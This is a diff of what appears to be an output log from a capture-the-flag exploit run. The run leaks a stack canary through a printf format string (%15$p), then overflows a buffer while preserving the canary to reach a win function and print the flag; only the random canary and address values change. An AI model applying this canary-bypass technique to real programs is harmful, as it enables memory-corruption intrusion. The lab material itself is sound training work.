@@ -129,7 +129,7 @@ protections: arch=amd64 RELRO=Partial canary=True NX=True PIE=False
     buffer at rbp-: 0x50
     canary at rbp-: 0x8
 [*] Find the printf argument index of the canary: leak %N$p and look for a word ending in 00
-    canary (%15$p): 0x3fcf9c84902ac400
+    canary (%15$p): 0xbd5382f1715bf00
 [*] Overflow: padding to the canary, the canary itself, saved rbp, then ret + win
     program output: b'Canary preserved.\nFLAG{leak_the_canary_keep_it_alive}\n\n'
 [+] FLAG: FLAG{leak_the_canary_keep_it_alive}
@@ -177,8 +177,8 @@ RELRO:      Partial RELRO
     NX:         NX enabled
     PIE:        No PIE (0x400000)
 [*] buffer at rbp-0x50, canary at rbp-0x8 -> 72 bytes of padding before the canary
-    leak: Name: Hi 0x7f1579609000 0x40128d 0x3fd5c028372c2300 0x4014e1 0x3fd5c028372c2300
-[*] canary = 0x3fd5c028372c2300 (random, lowest byte 00)
+    leak: Name: Hi 0x7f0be8f73000 0x40128d 0x9bd08d6188271200 0x4014e1 0x9bd08d6188271200
+[*] canary = 0x9bd08d6188271200 (random, lowest byte 00)
 Now your message: Canary preserved.
 FLAG{leak_the_canary_keep_it_alive}
 
